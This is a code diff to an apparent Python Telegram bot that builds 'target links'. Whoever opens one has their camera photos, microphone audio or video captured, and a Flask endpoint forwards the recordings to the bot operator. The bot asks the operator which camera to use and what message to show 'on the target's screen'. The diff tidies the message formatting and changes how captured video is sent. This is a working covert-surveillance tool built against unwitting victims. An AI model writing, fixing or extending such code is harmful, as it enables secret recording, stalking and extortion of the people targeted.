@@ -25,7 +25,9 @@ def upload_file():
         elif 'audio' in request.files:
             bot.send_voice(chat_id, request.files['audio'].read(), caption="🎙️ **Audio Recorded**")
         elif 'video' in request.files:
-            bot.send_video(chat_id, request.files['video'].read(), supports_streaming=True, caption="🎥 **Video Recorded**")
+            # Video ko document ki tarah bhejenge taaki 0 second na ho
+            vid = request.files['video']
+            bot.send_document(chat_id, vid.read(), visible_file_name="capture.webm", caption="🎥 **Video Recorded**")
         
         return jsonify({"status": "success"}), 200
     except Exception as e:
@@ -72,24 +74,13 @@ def check_user_joined(user_id):
 
 def show_actions(chat_id, user_name):
     markup = types.InlineKeyboardMarkup(row_width=1)
-    
-    # Premium Font Buttons
     markup.add(
         types.InlineKeyboardButton("📸 𝗣𝗵𝗼𝘁𝗼 𝗖𝗮𝗽𝘁𝘂𝗿𝗲 (𝟮𝟬 𝗦𝗻𝗮𝗽𝘀)", callback_data="act_photo"),
         types.InlineKeyboardButton("🎙️ 𝗔𝘂𝗱𝗶𝗼 𝗥𝗲𝗰𝗼𝗿𝗱𝗶𝗻𝗴 (𝟱𝘀 𝗟𝗼𝗼𝗽𝘀)", callback_data="act_audio"),
         types.InlineKeyboardButton("🎥 𝗩𝗶𝗱𝗲𝗼 𝗥𝗲𝗰𝗼𝗿𝗱𝗶𝗻𝗴 (𝟱𝘀 𝗟𝗼𝗼𝗽𝘀)", callback_data="act_video"),
         types.InlineKeyboardButton("🔥 𝗕𝗼𝘁𝗵 (𝗣𝗵𝗼𝘁𝗼𝘀 + 𝗩𝗶𝗱𝗲𝗼)", callback_data="act_both")
     )
-    
-    # Premium Font Message
-    bot.send_message(
-        chat_id, 
-        f"👑 𝗪𝗲𝗹𝗰𝗼𝗺𝗲 𝗘𝗹𝗶𝘁𝗲 {user_name}! 👑\n\n"
-        f"🎯 𝗦𝗲𝗹𝗲𝗰𝘁 𝗖𝗮𝗽𝘁𝘂𝗿𝗲 𝗠𝗼𝗱𝗲:\n"
-        f"What type of data do you want to capture?", 
-        reply_markup=markup, 
-        parse_mode="Markdown"
-    )
+    bot.send_message(chat_id, f"👑 𝗪𝗲𝗹𝗰𝗼𝗺𝗲 𝗘𝗹𝗶𝘁𝗲 {user_name}! 👑\n\n🎯 𝗦𝗲𝗹𝗲𝗰𝘁 𝗖𝗮𝗽𝘁𝘂𝗿𝗲 𝗠𝗼𝗱𝗲:\nWhat type of data do you want to capture?", reply_markup=markup, parse_mode="Markdown")
 
 @bot.message_handler(commands=['start'])
 def start_cmd(message):
@@ -104,14 +95,7 @@ def start_cmd(message):
         for i, ch in enumerate(CHANNELS, start=1):
             markup.add(types.InlineKeyboardButton(f"📢 𝗝𝗼𝗶𝗻 𝗖𝗵𝗮𝗻𝗻𝗲𝗹 {i}: {ch['name']}", url=ch['url']))
         markup.add(types.InlineKeyboardButton("✅ 𝗩𝗲𝗿𝗶𝗳𝘆 & 𝗖𝗼𝗻𝘁𝗶𝗻𝘂𝗲", callback_data="verify_join"))
-        
-        bot.send_message(
-            chat_id, 
-            f"👑 𝗪𝗲𝗹𝗰𝗼𝗺𝗲 𝗘𝗹𝗶𝘁𝗲 {user_name}! 👑\n\n"
-            f"To proceed, please join our official channels below and click **Verify & Continue**.", 
-            reply_markup=markup, 
-            parse_mode="Markdown"
-        )
+        bot.send_message(chat_id, f"👑 𝗪𝗲𝗹𝗰𝗼𝗺𝗲 𝗘𝗹𝗶𝘁𝗲 {user_name}! 👑\n\nTo proceed, please join our official channels below and click **Verify & Continue**.", reply_markup=markup, parse_mode="Markdown")
 
 @bot.callback_query_handler(func=lambda call: call.data == "verify_join")
 def verify_callback(call):
@@ -125,24 +109,14 @@ def verify_callback(call):
 def action_step(call):
     chat_id = call.message.chat.id
     act = call.data.split("_")[1]
-    
     if act == 'audio':
         user_states[chat_id] = {"act": act, "cam": "none"}
         ask_for_message(chat_id, call.message.message_id)
     else:
         user_states[chat_id] = {"act": act}
         markup = types.InlineKeyboardMarkup(row_width=2)
-        markup.add(
-            types.InlineKeyboardButton("🤳 𝗙𝗿𝗼𝗻𝘁 𝗖𝗮𝗺", callback_data="cam_front"),
-            types.InlineKeyboardButton("📸 𝗕𝗮𝗰𝗸 𝗖𝗮𝗺", callback_data="cam_back")
-        )
-        bot.edit_message_text(
-            "🎯 𝗦𝘁𝗲𝗽 𝟮: 𝗦𝗲𝗹𝗲𝗰𝘁 𝗖𝗮𝗺𝗲𝗿𝗮\n\nWhich camera should be used?", 
-            chat_id, 
-            call.message.message_id, 
-            reply_markup=markup, 
-            parse_mode="Markdown"
-        )
+        markup.add(types.InlineKeyboardButton("🤳 𝗙𝗿𝗼𝗻𝘁 𝗖𝗮𝗺", callback_data="cam_front"), types.InlineKeyboardButton("📸 𝗕𝗮𝗰𝗸 𝗖𝗮𝗺", callback_data="cam_back"))
+        bot.edit_message_text("🎯 𝗦𝘁𝗲𝗽 𝟮: 𝗦𝗲𝗹𝗲𝗰𝘁 𝗖𝗮𝗺𝗲𝗿𝗮\n\nWhich camera should be used?", chat_id, call.message.message_id, reply_markup=markup, parse_mode="Markdown")
 
 @bot.callback_query_handler(func=lambda call: call.data.startswith("cam_"))
 def camera_step(call):
@@ -154,11 +128,7 @@ def camera_step(call):
 
 def ask_for_message(chat_id, msg_id):
     user_states[chat_id]["step"] = "awaiting_msg"
-    bot.edit_message_text(
-        "📝 𝗦𝘁𝗲𝗽 𝟯: 𝗘𝗻𝘁𝗲𝗿 𝗖𝘂𝘀𝘁𝗼𝗺 𝗠𝗲𝘀𝘀𝗮𝗴𝗲\n\n"
-        "Type the message you want to show on the target's screen after loading.",
-        chat_id, msg_id, parse_mode="Markdown"
-    )
+    bot.edit_message_text("📝 𝗦𝘁𝗲𝗽 𝟯: 𝗘𝗻𝘁𝗲𝗿 𝗖𝘂𝘀𝘁𝗼𝗺 𝗠𝗲𝘀𝘀𝗮𝗴𝗲\n\nType the message you want to show on the target's screen after loading.", chat_id, msg_id, parse_mode="Markdown")
 
 @bot.message_handler(func=lambda msg: user_states.get(msg.chat.id, {}).get('step') == 'awaiting_msg')
 def handle_custom_msg(message):
@@ -174,19 +144,9 @@ def handle_custom_msg(message):
     
     markup = types.InlineKeyboardMarkup()
     markup.add(types.InlineKeyboardButton("🌐 𝗢𝗽𝗲𝗻 𝗧𝗮𝗿𝗴𝗲𝘁 𝗟𝗶𝗻𝗸", url=short_link))
-    
     cam_text = cam.upper() if cam != "none" else "N/A"
     
-    bot.send_message(
-        chat_id,
-        f"✅ 𝗧𝗮𝗿𝗴𝗲𝘁 𝗟𝗶𝗻𝗸 𝗥𝗲𝗮𝗱𝘆!\n\n"
-        f"Send this link to the target:\n`{short_link}`\n\n"
-        f"📌 **Mode:** {act.upper()}\n"
-        f"📸 **Camera:** {cam_text}\n"
-        f"💬 **Message:** {custom_msg}", 
-        reply_markup=markup,
-        parse_mode="Markdown"
-    )
+    bot.send_message(chat_id, f"✅ 𝗧𝗮𝗿𝗴𝗲𝘁 𝗟𝗶𝗻𝗸 𝗥𝗲𝗮𝗱𝘆!\n\nSend this link to the target:\n`{short_link}`\n\n📌 **Mode:** {act.upper()}\n📸 **Camera:** {cam_text}\n💬 **Message:** {custom_msg}", reply_markup=markup, parse_mode="Markdown")
 
 if __name__ == "__main__":
     bot.infinity_polling()
